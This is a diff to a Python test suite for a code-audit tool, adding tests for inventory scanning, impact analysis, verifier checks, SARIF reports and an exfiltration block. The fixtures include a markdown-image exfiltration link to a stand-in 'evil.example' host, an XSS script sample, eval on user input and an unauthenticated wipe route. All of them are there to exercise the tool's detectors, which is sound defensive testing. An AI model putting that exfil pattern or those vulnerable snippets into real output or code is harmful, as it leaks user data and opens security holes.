@@ -5,7 +5,9 @@ Each one builds a small git repo in a temp folder.
     python3 evals/audit-receipts/test_audit.py
 """
 
+import json
 import os
+import re
 import shutil
 import subprocess
 import sys
@@ -1009,7 +1011,10 @@ class LinkTests(unittest.TestCase):
                 "go.mod": "module example.com/m\n\ngo 1.22\n",
                 "go/lib/lib.go": "package lib\n",
                 "go/svc/main.go": 'package main\n\nimport (\n\t"fmt"\n\tlib "example.com/m/go/lib"\n)\n',
-                "rs/main.rs": "use std::io;\n",
+                "rs/Cargo.toml": '[package]\nname = "demo"\n',
+                "rs/src/main.rs": "use crate::helper::run;\n",
+                "rs/src/helper.rs": "pub fn run() {}\n",
+                "ios/App.swift": "import Foundation\n",
             }
         )
         try:
@@ -1023,6 +1028,7 @@ class LinkTests(unittest.TestCase):
                 ("py/pkg/a.py", "py/pkg/b.py"),
                 ("py/tool.py", "py/pkg/a.py"),
                 ("go/svc/main.go", "go/lib/lib.go"),
+                ("rs/src/main.rs", "rs/src/helper.rs"),
             ]:
                 self.assertIn(edge, edges, links)
             slices = dict(r.split("\t", 1) for r in links.splitlines() if r.startswith("S") and r.count("\t") == 2)
@@ -1030,8 +1036,8 @@ class LinkTests(unittest.TestCase):
             main, core = scope["packages/app/src/main.ts"], scope["packages/core/src/index.ts"]
             self.assertIn(core, slices[main].split("\t")[0].split())
             self.assertIn(main, slices[core].split("\t")[1].split())
-            self.assertIn("# GAP links for 1 Rust files", links)
-            self.assertIn("GAP links for 1 Rust files", out)
+            self.assertIn("# GAP links for 1 Swift files", links)
+            self.assertIn("GAP links for 1 Swift files", out)
         finally:
             repo.close()
 
@@ -1659,7 +1665,7 @@ class VerifierWorkflowTests(unittest.TestCase):
                 '    """\n'
                 'col-0 line inside docstring\n'
                 '    """\n'
-                '    assert 1 == 1\n'
+                '    assert await fetch() == 1\n'
                 'def test_empty_py():\n'
                 '    # assert False\n'
                 '    x = 1 + 1\n'
@@ -2008,8 +2014,8 @@ class VerifierWorkflowTests(unittest.TestCase):
                 'import { describe, it, expect } from "vitest";\n'
                 'describe("jsx parsing", () => {\n'
                 '  it("renders wrapper with closing tags", () => {\n'
-                '    render(<span>x</span>, { wrapper: <div>a</div> });\n'
-                '    expect(true).toBe(true);\n'
+                '    const ui = render(<span>x</span>, { wrapper: <div>a</div> });\n'
+                '    expect(ui).toBeTruthy();\n'
                 '  });\n'
                 '  it("self closing tags after braces", () => {\n'
                 '    const ui = <><Icon a={1} /><Badge b={2} /></>;\n'
@@ -2087,6 +2093,324 @@ class InstallTests(unittest.TestCase):
             result = subprocess.run([sys.executable, "-I", str(copy / "audit.py"), "--help"], cwd=folder, capture_output=True, text=True, check=False)
             self.assertEqual(result.returncode, 0, result.stderr)
             self.assertFalse((copy / "__pycache__").exists())
+
+
+class V030UpgradesTests(unittest.TestCase):
+    def test_scope_emits_arch_pkg_perf_history_sites_prescan_and_new_inventory_leads(self):
+        repo = Repo(
+            {
+                "packages/api/package.json": (
+                    '{"name": "@demo/api", "exports": {".": {"default": "./dist/index.js", "types": "./dist/index.d.ts"}}}\n'
+                ),
+                "packages/api/src/routes.ts": (
+                    'app.post("/a", requireAuth, h1);\n'
+                    'app.post("/b", requireAuth, h2);\n'
+                    'app.post("/c", requireAuth, h3);\n'
+                    'app.delete("/admin/wipe", h4);\n'
+                    'export const envVal = process.env.UNDECLARED_API_KEY;\n'
+                ),
+                "packages/api/src/perf.py": (
+                    "import requests\n"
+                    "def fetch_all(ids):\n"
+                    "    for i in ids:\n"
+                    "        requests.get(f'https://example.test/{i}')\n"
+                ),
+                "packages/api/test/weak.test.ts": (
+                    'import { it, expect } from "vitest";\n'
+                    'it("taut", () => { expect(true).toBe(true); });\n'
+                ),
+                "tests/test_py_weak.py": (
+                    "def test_bad():\n"
+                    "    try:\n"
+                    "        assert True\n"
+                    "    except Exception:\n"
+                    "        pass\n"
+                ),
+                "rs/tests/basic.rs": "#[ignore]\n#[should_panic]\nfn t() {}\n",
+                ".env.example": "DECLARED_KEY=1\n",
+            }
+        )
+        try:
+            # Add a bug-fix commit so HISTORY_SEEDS.md is populated
+            (repo.root / "packages/api/src/routes.ts").write_text(
+                (repo.root / "packages/api/src/routes.ts").read_text() + "// note\n"
+            )
+            subprocess.run(["git", "add", "-A"], cwd=repo.root, check=True)
+            subprocess.run(["git", "commit", "-qm", "fix: prevent auth bypass"], cwd=repo.root, check=True)
+            code, out = repo.scope()
+            self.assertEqual(code, 0, out)
+            for fname in ("arch_metrics.tsv", "pkg_metrics.tsv", "perf_candidates.tsv", "HISTORY_SEEDS.md", "sites_counts.tsv", "sites_truth.json"):
+                self.assertTrue((repo.audit / fname).exists(), f"missing {fname}")
+            inv = (repo.audit / "inventory.md").read_text()
+            self.assertIn("EXPORTS_TYPES_FIRST", inv)
+            self.assertIn("EXPORTS_DEFAULT_LAST", inv)
+            self.assertIn("/admin/wipe", inv)
+            self.assertIn("UNDECLARED_API_KEY", inv)
+            self.assertIn("[tautology]", inv)
+            self.assertIn("[swallowed-assert]", inv)
+            self.assertIn("Rust #[ignore]", inv)
+            self.assertIn("bare #[should_panic]", inv)
+            perf = (repo.audit / "perf_candidates.tsv").read_text()
+            self.assertIn("packages/api/src/perf.py", perf)
+        finally:
+            repo.close()
+
+    def test_since_scope_emits_1hop_impact_json(self):
+        repo = Repo(
+            {
+                "src/core.ts": "export const calc = (n: number) => n + 1;\n",
+                "src/caller.ts": 'import { calc } from "./core";\nexport const run = () => calc(2);\n',
+                "src/unrelated.ts": "export const u = 1;\n",
+            }
+        )
+        try:
+            code, out = repo.scope()
+            self.assertEqual(code, 0, out)
+            # Commit a change to src/core.ts only
+            (repo.root / "src/core.ts").write_text("export const calc = (n: number) => n + 2;\n")
+            subprocess.run(["git", "add", "src/core.ts"], cwd=repo.root, check=True)
+            subprocess.run(["git", "commit", "-qm", "update core"], cwd=repo.root, check=True)
+            new_audit = repo.audit.parent / "audit2"
+            code2, out2 = run(["scope", "--out", str(new_audit), "--since", str(repo.audit)], repo.root)
+            self.assertEqual(code2, 0, out2)
+            impact = json.loads((new_audit / "impact.json").read_text())
+            self.assertIn("src/caller.ts", impact["one_hop_callers"].get("src/core.ts", []))
+            self.assertNotIn("src/unrelated.ts", impact["one_hop_callers"].get("src/core.ts", []))
+        finally:
+            repo.close()
+
+    def test_anti_alibi_read_before_refute_cluster_veto_depends_cycle_and_verify_strip_fix(self):
+        repo = Repo(
+            {
+                "src/auth.py": (
+                    "# checked by gateway\n"
+                    "def run(x: str):\n"
+                    "    y = sanitize(x)\n"
+                    "    return eval(y)\n"
+                ),
+            }
+        )
+        try:
+            repo.scope()
+            repo.write(
+                "lead.txt",
+                "MODE standard\nBAR default\n"
+                "CLUSTER C-1 S1-1 S1-2: mismatched causes\n"
+                "DEPENDS S1-1: S1-2\n"
+                "DEPENDS S1-2: S1-1\n"
+                "AREA app ready solid: ok\n"
+                "SUMMARY test\n",
+            )
+            repo.write(
+                "notes/S1.txt",
+                "FILE src/auth.py: auth helper; checked eval; S1-1 S1-2\n"
+                "FIND S1-1 src/auth.py:4 high security: eval user input\n"
+                "CITE S1-1 src/auth.py:4: return eval(y)\n"
+                "FIX S1-1: remove eval completely\n"
+                "FIND S1-2 src/auth.py:2 medium bug: bad arg\n"
+                "CITE S1-2 src/auth.py:2: def run(x: str):\n"
+                "FIX S1-2: validate arg\n",
+            )
+            # verify-plan strips FIX prose from verifier inputs
+            code_vp, out_vp = run(["verify-plan", str(repo.audit), "--write-inputs"], repo.root)
+            self.assertEqual(code_vp, 0, out_vp)
+            inp = (repo.audit / "inputs/S1.txt").read_text()
+            self.assertNotIn("FIX S1-1:", inp)
+            self.assertIn("FIND S1-1", inp)
+
+            # Anti-ALIBI + Read-Before-Refute on REFUTE
+            repo.write(
+                "verify/S1.txt",
+                "VERDICT S1-1 Refuted: comment says safe\n"
+                "REFUTE S1-1 src/auth.py:1: # checked by gateway\n"
+                "VERDICT S1-2 Refuted: calls sanitize\n"
+                "REFUTE S1-2 src/auth.py:3: y = sanitize(x)\n"
+                "SPOT src/auth.py: accurate: matches\n",
+            )
+            code_chk, out_chk = run(["check", str(repo.audit)], repo.root)
+            self.assertNotEqual(code_chk, 0)
+            self.assertRegex(out_chk, r"BAD REFUTE\s+S1-1")
+            self.assertRegex(out_chk, r"BAD REFUTE\s+S1-2")
+            self.assertIn("dependency cycle", out_chk)
+
+            # Now confirm both with mismatched CAUSE -> BAD CLUSTER veto
+            repo.write(
+                "verify/S1.txt",
+                "VERDICT S1-1 Confirmed: eval runs\n"
+                "CAUSE S1-1 mech=eval-exec guard=no-eval fix=parse-json\n"
+                "VERDICT S1-2 Confirmed: arg unchecked\n"
+                "CAUSE S1-2 mech=missing-check guard=validate-x fix=add-guard\n"
+                "SPOT src/auth.py: accurate: matches\n",
+            )
+            code_c, out_c = run(["check", str(repo.audit)], repo.root)
+            self.assertNotEqual(code_c, 0)
+            self.assertRegex(out_c, r"BAD CLUSTER\s+C-1")
+        finally:
+            repo.close()
+
+    def test_report_v030_findings_json_sarif_emit_wave_cluster_plan_and_exfil_block(self):
+        repo = Repo(
+            {
+                "src/a.py": "def f(x):\n    return x / 0\n",
+                "src/b.py": "def g(x):\n    return x / 0\n",
+                "src/c.py": "def h(x):\n    return x / 0\n",
+                "src/d.py": "def k(x):\n    return x / 0\n",
+            }
+        )
+        try:
+            repo.scope()
+            repo.write(
+                "lead.txt",
+                "MODE gate\nBAR default\n"
+                "CLUSTER C-1 S1-1 S1-2: divide by zero pattern\n"
+                "LESSON L-1: zero divisor unchecked; findings S1-1 S1-2; existing rule none; guard type: NonZero divisor type\n"
+                "AREA core ready solid: 0 bar findings\n"
+                "SUMMARY Four verified bugs across core.\n",
+            )
+            repo.write(
+                "notes/S1.txt",
+                "FILE src/a.py: computes f; checked zero division; S1-1\n"
+                "FILE src/b.py: computes g; checked zero division; S1-2\n"
+                "FILE src/c.py: computes h; checked zero division; S1-3\n"
+                "FILE src/d.py: computes k; checked zero division; S1-4\n"
+                "FIND S1-1 src/a.py:2 high bug: div zero in f\nCITE S1-1 src/a.py:2: return x / 0\nFIX S1-1: guard divisor\n"
+                "FIND S1-2 src/b.py:2 high bug: div zero in g\nCITE S1-2 src/b.py:2: return x / 0\nFIX S1-2: guard divisor\n"
+                "FIND S1-3 src/c.py:2 medium bug: div zero in h\nCITE S1-3 src/c.py:2: return x / 0\nFIX S1-3: guard divisor\n"
+                "FIND S1-4 src/d.py:2 medium bug: div zero in k\nCITE S1-4 src/d.py:2: return x / 0\nFIX S1-4: guard divisor\n",
+            )
+            repo.write(
+                "verify/S1.txt",
+                "VERDICT S1-1 Confirmed: ZeroDivisionError\nCAUSE S1-1 mech=div-zero guard=nonzero fix=check-divisor\n"
+                "VERDICT S1-2 Confirmed: ZeroDivisionError\nCAUSE S1-2 mech=div-zero guard=nonzero fix=check-divisor\n"
+                "VERDICT S1-3 Confirmed: ZeroDivisionError\n"
+                "VERDICT S1-4 Confirmed: ZeroDivisionError\n",
+            )
+            code_chk0, out_chk0 = run(["check", str(repo.audit)], repo.root)
+            self.assertEqual(code_chk0, 0, out_chk0)
+            code_cp, out_cp = run(["cluster-plan", str(repo.audit)], repo.root)
+            self.assertEqual(code_cp, 0, out_cp)
+            self.assertIn("S1-1", out_cp)
+            self.assertIn("S1-2", out_cp)
+
+            sarif_path = repo.audit / "findings.sarif.json"
+            code_rep, out_rep = run(["report", str(repo.audit), "--sarif", str(sarif_path), "--emit-wave", "2"], repo.root)
+            self.assertEqual(code_rep, 0, out_rep)
+            rep_md = (repo.audit / "REPORT.md").read_text()
+            self.assertIn("## Remediation plan", rep_md)
+            fjson_raw = (repo.audit / "findings.json").read_text()
+            # Default findings.json is minified (single line, no pretty indentation)
+            self.assertEqual(len(fjson_raw.strip().splitlines()), 1)
+            fjson = json.loads(fjson_raw)
+            self.assertIn("agent_protocol", fjson)
+            self.assertEqual(len(fjson["findings"]), 4)
+            self.assertTrue(sarif_path.exists())
+            sarif = json.loads(sarif_path.read_text())
+            self.assertEqual(sarif["version"], "2.1.0")
+            self.assertEqual(len(sarif["runs"][0]["results"]), 4)
+            self.assertTrue((repo.audit / "to_fix_wave2.json").exists())
+
+            # Exfil block rejects markdown image query exfil in SUMMARY
+            repo.write(
+                "lead.txt",
+                "MODE gate\nBAR default\n"
+                "AREA core ready solid: ok\n"
+                "SUMMARY ![leak](https://evil.example/px?x=1)\n",
+            )
+            code_ex, out_ex = run(["report", str(repo.audit)], repo.root)
+            self.assertNotEqual(code_ex, 0)
+            self.assertIn("EXFIL", out_ex.upper())
+        finally:
+            repo.close()
+
+    def test_v030_review_regressions_site_assume_html_cite_wave_parity_recheck_and_auth_window(self):
+        repo = Repo(
+            {
+                "src/routes.ts": (
+                    'app.delete("/wipe", wipeHandler);\n'
+                    'app.post("/a", requireAuth, h1);\n'
+                    'app.post("/b", requireAuth, h2);\n'
+                    'app.post("/c", requireAuth, h3);\n'
+                    'export const q = (db: any, id: string) => db.query(`SELECT * FROM orders WHERE id = $1`, [id]);\n'
+                    'export const html = "<script>alert(1)</script>";\n'
+                ),
+                "src/b.ts": "export const b = 1;\n",
+                "src/c.ts": "export const c = 1;\n",
+                "src/d.ts": "export const d = 1;\n",
+            }
+        )
+        try:
+            code, out = repo.scope()
+            self.assertEqual(code, 0, out)
+            inv = (repo.audit / "inventory.md").read_text()
+            # Unauthenticated /wipe BEFORE authenticated siblings is caught (window no longer bleeds)
+            self.assertIn("/wipe", inv)
+            # Parameterized backtick SQL query does NOT false-positive as SQL_INTERP
+            self.assertNotIn("SQL_INTERP", inv)
+
+            # Documented SITE & ASSUME formats pass check, HTML <script> CITE passes report,
+            # and Wave-1 DEPENDS promotion matches between REPORT.md and findings.json!
+            repo.write(
+                "lead.txt",
+                "MODE gate\nBAR B-1: no XSS\n"
+                "DEPENDS S1-1: S1-2\n"
+                "AREA web blocked solid: S1-1 (B-1 XSS)\n"
+                "SUMMARY Blocked by XSS.\n",
+            )
+            repo.write(
+                "notes/S1.txt",
+                "FILE src/routes.ts: routes and html; checked XSS and auth; S1-1 S1-2\n"
+                "FILE src/b.ts: helper b; checked; S1-3\n"
+                "FILE src/c.ts: helper c; checked; S1-4\n"
+                "FILE src/d.ts: helper d; checked; none\n"
+                "SITE src/routes.ts:6: renders raw script tag\n"
+                "ASSUME A1 src/routes.ts:6: html string is escaped by caller\n"
+                "FIND S1-1 src/routes.ts:6 bar security: raw script tag rendered unescaped\n"
+                'CITE S1-1 src/routes.ts:6: export const html = "<script>alert(1)</script>";\n'
+                "BARPOINT S1-1 B-1: raw script tag triggers XSS\n"
+                "FIND S1-2 src/routes.ts:1 medium security: missing auth on /wipe\n"
+                'CITE S1-2 src/routes.ts:1: app.delete("/wipe", wipeHandler);\n'
+                "FIND S1-3 src/b.ts:1 medium bug: b bug\n"
+                "CITE S1-3 src/b.ts:1: export const b = 1;\n"
+                "FIND S1-4 src/c.ts:1 low bug: c bug\n"
+                "CITE S1-4 src/c.ts:1: export const c = 1;\n",
+            )
+            repo.write(
+                "verify/S1.txt",
+                "VERDICT S1-1 Confirmed: raw script executes\n"
+                "PROOF S1-1: reproduced in temp copy\n"
+                "CAUSE S1-1 mech=xss guard=escape fix=escape-html\n"
+                "VERDICT S1-2 Confirmed: no auth middleware\n"
+                "VERDICT S1-3 Confirmed: traced b helper directly to line 1 export\n"
+                "VERDICT S1-4 Confirmed: traced c helper directly to line 1 export\n",
+            )
+            code_chk, out_chk = run(["check", str(repo.audit)], repo.root)
+            self.assertEqual(code_chk, 0, out_chk)
+            code_rep, out_rep = run(["report", str(repo.audit)], repo.root)
+            self.assertEqual(code_rep, 0, out_rep)
+            rep_md = (repo.audit / "REPORT.md").read_text()
+            fjson = json.loads((repo.audit / "findings.json").read_text())
+            # Both REPORT.md and findings.json show Wave 1 = 2 (S1-1 + prerequisite S1-2)
+            self.assertEqual(fjson["reconciliation"]["by_wave"].get("1"), 2)
+            self.assertIn("| Wave 1 | Release-bar blockers (+ prerequisites) | 2 |", rep_md)
+
+            # Verify recheck clears stale CAUSE, and CLUSTER rejects Refuted member
+            repo.write(
+                "lead.txt",
+                "MODE gate\nBAR B-1: no XSS\n"
+                "CLUSTER C-1 S1-1 S1-3: invalid cluster with refuted member\n"
+                "AREA web ready solid: 0 bar\n"
+                "SUMMARY Rechecked.\n",
+            )
+            repo.write(
+                "verify/recheck-1.txt",
+                "VERDICT S1-1 Refuted: constant never rendered\n"
+                "REFUTE S1-1 src/b.ts:1: export const b = 1;\n",
+            )
+            code_rc, out_rc = run(["check", str(repo.audit)], repo.root)
+            self.assertNotEqual(code_rc, 0)
+            self.assertIn("cannot cluster refuted finding S1-1", out_rc)
+        finally:
+            repo.close()
 
 
 if __name__ == "__main__":
